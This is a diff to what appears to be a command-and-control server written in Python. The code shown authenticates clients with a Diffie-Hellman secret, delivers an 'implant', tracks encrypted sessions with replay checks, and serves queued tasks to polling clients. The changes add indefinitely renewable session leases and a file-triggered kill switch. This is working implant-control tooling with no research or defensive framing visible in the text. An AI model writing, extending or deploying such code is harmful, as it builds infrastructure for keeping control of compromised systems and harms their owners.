@@ -67,9 +67,11 @@ try:
     with open(os.path.join(V2, "dh.json")) as _f:
         DHS = int(json.load(_f)["s"], 16)
     PATH, GATE, LIFE = _C["path"], re.compile(_C["gate"]), int(_C["life"])
+    LEASE = max(120, int(_C.get("lease") or 600))
 except Exception:
     PATH = GATE = DHS = None
     LIFE = 0
+    LEASE = 600
 LOCK = threading.Lock()
 SESS = {}
 try:
@@ -221,10 +223,12 @@ def handshake(body, src, ua):
         reg["used"] = reg.get("used", 0) + 1
         reg.setdefault("sids", []).append(sid.hex())
         _wjson(rp, reg)
-        end = now + LIFE + 60
+        unlimited = LIFE <= 0
+        end = (now + LEASE) if unlimited else (now + LIFE + 60)
+        meta = dict(info, sid=sid.hex(), hs_t=round(now, 3), end=round(end, 3), unlimited=unlimited,
+                    implant_sha256=H(imp).hexdigest())
         SESS[sid] = {"canary": can, "kc": H(K + b"c2s").digest(), "ks": H(K + b"s2c").digest(), "q": 0, "end": end,
-                     "polls": 0}
-        meta = dict(info, sid=sid.hex(), hs_t=round(now, 3), end=round(end, 3), implant_sha256=H(imp).hexdigest())
+                     "polls": 0, "unlimited": unlimited, "meta": meta}
         _wjson(os.path.join(V2, "sessions", sid.hex() + ".json"), meta)
         ev("hs_ok", authed=True, sid=sid.hex(), **info)
         ev("implant_sent", authed=True, sid=sid.hex(), canary=can, bytes=len(imp), sha256=meta["implant_sha256"])
@@ -270,7 +274,7 @@ def session(body, src, ua):
         ev("unauth", why="no-session", sid=sid.hex(), src=src, ua=ua, authed=False, blen=len(body))
         return None
     sidhex, can = sid.hex(), s["canary"]
-    if time.time() > s["end"]:
+    if s["end"] and time.time() > s["end"]:
         ev("unauth", why="session-expired", sid=sidhex, canary=can, src=src, ua=ua, authed=False)
         return None
     try:
@@ -280,11 +284,31 @@ def session(body, src, ua):
         ev("unauth", why="session-mac", sid=sidhex, canary=can, src=src, ua=ua, authed=False, blen=len(body))
         return None
     q = j.get("q")
+    stop_path = os.path.join(V2, "queue", sidhex, ".terminate")
+    terminated = False
     with LOCK:
         if not isinstance(q, int) or q <= s["q"]:
             ev("unauth", why="replay", sid=sidhex, canary=can, src=src, ua=ua, authed=False, q=q, last_q=s["q"])
             return None
         s["q"] = q
+        terminated = os.path.exists(stop_path)
+        if not terminated and s.get("unlimited"):
+            s["end"] = time.time() + LEASE
+            meta = s.get("meta")
+            if isinstance(meta, dict):
+                meta = dict(meta)
+                meta["end"] = round(s["end"], 3)
+                s["meta"] = meta
+                _wjson(os.path.join(V2, "sessions", sidhex + ".json"), meta)
+    if terminated:
+        with LOCK:
+            SESS.pop(sid, None)
+        try:
+            os.unlink(stop_path)
+        except OSError:
+            pass
+        ev("session_killed", authed=True, sid=sidhex, canary=can, q=q)
+        return W(s["ks"], b"s2c" + sid, json.dumps({"q": q, "t": [], "now": time.time(), "kill": True}).encode())
     m = j.get("m")
     base = {"authed": True, "sid": sidhex, "canary": can, "src": src, "ua": ua, "q": q}
     if m == "hi":
